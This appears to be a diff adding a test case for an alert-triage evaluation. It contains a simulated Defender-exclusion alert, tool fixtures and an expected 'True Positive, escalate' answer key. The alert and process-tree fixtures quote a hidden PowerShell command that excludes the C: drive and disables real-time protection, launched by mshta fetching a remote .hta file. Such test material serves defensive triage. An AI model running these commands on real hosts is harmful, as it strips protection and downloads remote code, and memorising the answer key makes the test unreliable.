@@ -1,0 +1,140 @@
+{
+ "name": "defender_exclusion_whole_drive_tp",
+ "tags": [
+  "malicious"
+ ],
+ "why": "mshta from a remote .hta starts hidden PowerShell that excludes the whole C: drive and turns off real-time protection.",
+ "alert": {
+  "_id": "case-defender_exclusion_whole_drive_tp",
+  "_source": {
+   "@timestamp": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.original_time": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.rule.rule_id": "2c17e5d7-08b9-43b2-b58a-0270d65ac85b",
+   "kibana.alert.rule.name": "Windows Defender Exclusions Added via PowerShell",
+   "kibana.alert.rule.type": "eql",
+   "kibana.alert.severity": "medium",
+   "kibana.alert.risk_score": 47,
+   "kibana.alert.reason": "process event with process powershell.exe, parent process mshta.exe, by kdiaz on ws-019 created medium alert Windows Defender Exclusions Added via PowerShell.",
+   "kibana.alert.rule.threat": [
+    {
+     "framework": "MITRE ATT&CK",
+     "tactic": {
+      "name": "Defense Evasion"
+     },
+     "technique": []
+    }
+   ],
+   "host": {
+    "name": "ws-019",
+    "os": {
+     "name": "Windows"
+    }
+   },
+   "process": {
+    "name": "powershell.exe",
+    "executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "command_line": "powershell -w hidden -c \"Add-MpPreference -ExclusionPath C:\\ ; Set-MpPreference -DisableRealtimeMonitoring $true\"",
+    "entity_id": "{DEF-2}",
+    "parent": {
+     "name": "mshta.exe",
+     "executable": "C:\\Windows\\System32\\mshta.exe",
+     "command_line": "mshta.exe http://update-cdn-check.top/i.hta",
+     "entity_id": "{PARENT-0001}"
+    },
+    "code_signature": {
+     "trusted": true,
+     "subject_name": "Microsoft Windows"
+    }
+   },
+   "user": {
+    "name": "kdiaz"
+   },
+   "event": {
+    "category": [
+     "process"
+    ],
+    "type": [
+     "start"
+    ]
+   }
+  }
+ },
+ "fixtures": {
+  "get_process_tree": [
+   {
+    "match": {},
+    "result": {
+     "process": {
+      "process.name": "powershell.exe",
+      "process.command_line": "powershell -w hidden -c \"Add-MpPreference -ExclusionPath C:\\ ; Set-MpPreference -DisableRealtimeMonitoring $true\"",
+      "user.name": "kdiaz"
+     },
+     "ancestors_oldest_last": [
+      {
+       "process.name": "mshta.exe",
+       "process.command_line": "mshta.exe http://update-cdn-check.top/i.hta",
+       "user.name": "kdiaz"
+      },
+      {
+       "process.name": "chrome.exe",
+       "process.command_line": "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\"",
+       "user.name": "kdiaz"
+      }
+     ],
+     "children": [],
+     "children_total": 0,
+     "children_distinct": 0
+    }
+   }
+  ],
+  "get_baseline": [
+   {
+    "match": {},
+    "result": {
+     "scope": "all hosts",
+     "days": 30,
+     "total_executions": 0,
+     "distinct_hosts": 0,
+     "days_with_activity": 0,
+     "first_seen": null,
+     "last_seen": "2026-11-18T09:14:07.000Z",
+     "top_users": [],
+     "top_parents": []
+    }
+   }
+  ],
+  "get_related_alerts": [
+   {
+    "match": {},
+    "result": {
+     "total_alerts": 2,
+     "distinct_rules": 2,
+     "rules": [
+      {
+       "rule": "Windows Defender Exclusions Added via PowerShell",
+       "count": 1,
+       "severity": "medium",
+       "tactics": [
+        "Defense Evasion"
+       ]
+      },
+      {
+       "rule": "Mshta Making Network Connections",
+       "count": 1,
+       "severity": "medium",
+       "tactics": [
+        "Defense Evasion"
+       ]
+      }
+     ],
+     "note": "includes the alert under investigation itself"
+    }
+   }
+  ]
+ },
+ "expected": {
+  "verdict": "True Positive",
+  "acceptable": [],
+  "must_escalate": true
+ }
+}
